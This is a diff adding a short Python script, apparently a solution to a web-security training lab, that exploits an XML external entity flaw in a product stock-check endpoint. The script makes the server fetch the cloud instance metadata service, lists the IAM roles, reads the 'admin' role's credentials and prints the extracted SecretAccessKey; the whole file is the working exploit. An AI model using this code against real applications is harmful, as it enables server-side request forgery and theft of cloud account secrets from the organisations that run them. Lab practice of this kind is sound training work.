@@ -1,0 +1,47 @@
+import re
+import requests
+
+session = requests.session()
+base_url = input("Enter the lab URL: ").strip().rstrip("/")
+stock_url = f"{base_url}/product/stock"
+METADATA = "http://169.254.169.254/latest/meta-data/iam/security-credentials"
+
+
+def xxe_fetch(url):
+    """Make the XML parser fetch a URL and return the text echoed after 'Invalid product ID:'."""
+    xml_body = f"""<?xml version="1.0" encoding="UTF-8"?>
+<!DOCTYPE test [ <!ENTITY xxe SYSTEM "{url}"> ]>
+<stockCheck>
+    <productId>&xxe;</productId>
+    <storeId>1</storeId>
+</stockCheck>"""
+    try:
+        response = session.post(stock_url, data=xml_body.encode("utf-8"),
+                                headers={"Content-Type": "application/xml"}, timeout=10)
+    except requests.RequestException as e:
+        print(f"[*] Request failed: {e}")
+        return None
+
+    match = re.search(r"Invalid product ID:(.*)", response.text, re.S)
+    return match.group(1).strip() if match else None
+
+roles = xxe_fetch(f"{METADATA}/")
+if roles is None:
+    print("[*] Could not read the role list.")
+    exit(1)
+print(f"[*] Roles listed by the metadata endpoint: {roles}")
+
+
+creds = xxe_fetch(f"{METADATA}/admin")
+if creds is None:
+    print("[*] Could not read the admin credentials.")
+    exit(1)
+
+key = re.search(r'"SecretAccessKey"\s*:\s*"([^"]+)"', creds)
+if not key:
+    print("[*] SecretAccessKey not found. Raw response:")
+    print(creds[:300])
+    exit(1)
+
+print(f"[*] SecretAccessKey: {key.group(1)}")
+print("[*] Now i would simply refresh the tab to see it sovled...")
